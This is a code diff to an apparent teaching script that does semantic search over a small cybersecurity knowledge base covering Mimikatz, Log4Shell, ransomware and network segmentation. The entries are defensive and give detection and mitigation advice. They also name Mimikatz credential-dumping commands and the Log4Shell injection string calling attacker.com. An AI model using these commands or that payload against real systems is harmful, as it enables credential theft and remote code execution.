@@ -7,7 +7,6 @@
 # Requires: pip install sentence-transformers
 # No API key required.
 
-import re
 import numpy as np
 from sklearn.metrics.pairwise import cosine_similarity
 from sentence_transformers import SentenceTransformer
@@ -19,19 +18,12 @@ from sentence_transformers import SentenceTransformer
 
 KNOWLEDGE_BASE = {
     "mimikatz": """
-Mimikatz is a credential dumping tool that extracts plaintext passwords and NTLM hashes
-from Windows LSASS memory. It was created by Benjamin Delpy and is used by both red teams
-and threat actors. Common techniques include sekurlsa::logonpasswords for plaintext creds,
-lsadump::dcsync for domain replication, and kerberos::golden for Golden Ticket attacks.
-
-Detection relies on monitoring LSASS memory access by non-system processes using Sysmon
-Event ID 10. Unexpected access to lsass.exe from tools like procdump, taskmgr, or
-unsigned binaries should trigger high-severity alerts.
-
-Mitigations include enabling Windows Credential Guard, disabling WDigest authentication,
-placing high-value accounts in the Protected Users group, and enabling LSA Protection.
-For active directory environments, enable audit policies for privilege use and account
-management, and baseline normal dcsync behaviour to detect unauthorized replication.
+Mimikatz extracts plaintext passwords and NTLM hashes from Windows LSASS memory.
+Common techniques: sekurlsa::logonpasswords, lsadump::dcsync, kerberos::golden for Golden Ticket attacks.
+Detection: monitor LSASS memory access by non-system processes using Sysmon Event ID 10.
+Unexpected lsass.exe access from procdump, taskmgr, or unsigned binaries triggers high alerts.
+Mitigations: Credential Guard, disable WDigest, Protected Users group, LSA Protection.
+Audit directory service access (Event ID 4662); baseline normal replication to spot dcsync.
 """,
     "log4shell": """
 CVE-2021-44228 Log4Shell is a critical RCE vulnerability in Apache Log4j2 versions 2.0-beta9 through 2.14.1.
@@ -39,7 +31,7 @@ Attack vector: inject ${jndi:ldap://attacker.com/x} into any logged HTTP field.
 Exploitable via User-Agent, X-Forwarded-For, or any parameter that gets logged.
 No authentication required; CVSS score 10.0.
 Remediation: upgrade to Log4j 2.17.1 or later.
-Mitigation: set -Dlog4j2.formatMsgNoLookups=true.
+If you cannot upgrade yet: remove the JndiLookup class from the log4j-core jar.
 Detection: outbound LDAP from application servers; jndi patterns in web access logs.
 """,
     "ransomware": """
@@ -70,7 +62,7 @@ Business Email Compromise (BEC) uses lookalike domains and urgency to bypass scr
 Network segmentation limits lateral movement by dividing infrastructure into isolated zones.
 DMZ hosts internet-facing services; separate VLAN for OT and ICS systems; isolated network for domain controllers.
 Zero-trust architecture verifies every request and assumes breach at all times.
-Microsegmentation uses host-based firewall rules to restrict east-west traffic.
+Microsegmentation uses host-based or gateway firewalls to restrict east-west traffic.
 VLAN-based segmentation is fast to implement; SDN-based microsegmentation scales better.
 Document all segment boundaries and authorised communication paths in a network diagram.
 """,
@@ -141,7 +133,7 @@ print("\n" + "=" * 60)
 print("  TASK 3: Query Results")
 print("=" * 60)
 
-# The relevant document should appear at rank 1 for each query
+# Look at the document name on the first line of each query
 print()
 for query in QUERIES:
     results = retrieve(query, top_k=3)
